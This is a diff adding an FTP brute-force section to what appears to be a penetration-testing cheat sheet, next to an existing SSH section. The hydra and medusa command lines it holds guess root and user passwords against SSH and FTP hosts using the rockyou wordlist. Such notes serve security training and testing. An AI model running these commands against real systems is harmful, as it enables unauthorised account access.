@@ -16,3 +16,7 @@ Attack on SNMP. Can be use for other protocols
 ## SSH Brute Force
 Attack on SSH
 * `hydra -l root -P password-file.txt victim-ip ssh`
+
+## FTP Brute Force
+* Single user and 10 threads: `medusa -h 10.11.1.116 -u root -P /usr/share/wordlists/rockyou.txt -M ftp -t 10`
+* Multiple users and passwords: `medusa -h 192.168.1.108 -U user.txt -P pass.txt -M ftp`
